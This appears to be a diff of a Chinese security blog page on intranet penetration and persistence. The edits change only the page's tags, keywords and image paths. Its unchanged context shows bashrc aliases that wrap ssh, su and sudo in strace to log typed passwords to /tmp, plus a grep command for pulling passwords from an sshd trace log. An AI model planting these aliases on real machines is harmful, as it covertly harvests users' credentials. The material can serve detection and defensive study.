@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,Linux," />
+    <meta name="keywords" content="内网渗透,权限维持," />
   
 
   <script>
@@ -259,14 +259,14 @@
 <p>如下可以记录到密码，但是记录不到用户名</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">查看内容命令：</span><br><span class="line">grep -E &#x27;read\(6, &quot;.+\\0\\0\\0\\.+&quot;&#x27; /tmp/sshd.log</span><br><span class="line"></span><br><span class="line">或者查看内容中的 read(7, &quot;\f\0\0\0\f </span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/083/image-20220921200252000.jpg" alt="image-20220921200252000"></p>
+<p><img src="/images/notes/081/image-20220921200252000.jpg" alt="image-20220921200252000"></p>
 <h4 id="alias命令-与-bashrc-配合获取本地密码"><a href="#alias命令-与-bashrc-配合获取本地密码" class="headerlink" title="alias命令 与~&#x2F;.bashrc 配合获取本地密码"></a>alias命令 与~&#x2F;.bashrc 配合获取本地密码</h4><p>.bashrc配置文件在每次打开新的终端时，都要被读取，可以通过修改该配置文件来触发用户的命令操作<br>（以下命令都在用户登录后的终端进行触发）</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">1.  当终端中有ssh 命令启动时会触发记录</span><br><span class="line">alias ssh=&#x27;strace -o /tmp/sshpwd-`date &#x27;+%d%h%m%s&#x27;`.log -e read,write,connect -s 2048 ssh&#x27;</span><br><span class="line">2. 当su 切换用户时会记录</span><br><span class="line">alias su=&#x27;strace -o /tmp/supwd-`date &#x27;+%d%h%m%s&#x27;`.log -e read,write,connect -s 2048 su&#x27;</span><br><span class="line">3.使用sudo 特权时会记录</span><br><span class="line">alias sudo=&#x27;strace -o /tmp/sudopwd-`date &#x27;+%d%h%m%s&#x27;`.log -e read,write,connect -s 2048 sudo&#x27;</span><br></pre></td></tr></table></figure>
 
 <p>在如下mv 的后面进行刷新</p>
-<p><img src="/images/notes/083/image-20220921200252001.jpg" alt="image-20220921200252001"></p>
+<p><img src="/images/notes/081/image-20220921200252001.jpg" alt="image-20220921200252001"></p>
 <p>添加完之后进行刷新生效命令（有时候需要在新的终端进行刷新）： source .bashrc<br>查看记录文件，密码单个字符进行记录</p>
-<p><img src="/images/notes/083/image-20220921200252002.jpg" alt="image-20220921200252002"></p>
+<p><img src="/images/notes/081/image-20220921200252002.jpg" alt="image-20220921200252002"></p>
 
     </div>
   </div>
@@ -307,14 +307,8 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
-              #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/Linux/">
-              #Linux
+            <a href="/tags/%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/">
+              #权限维持
             </a>
           </span>
           
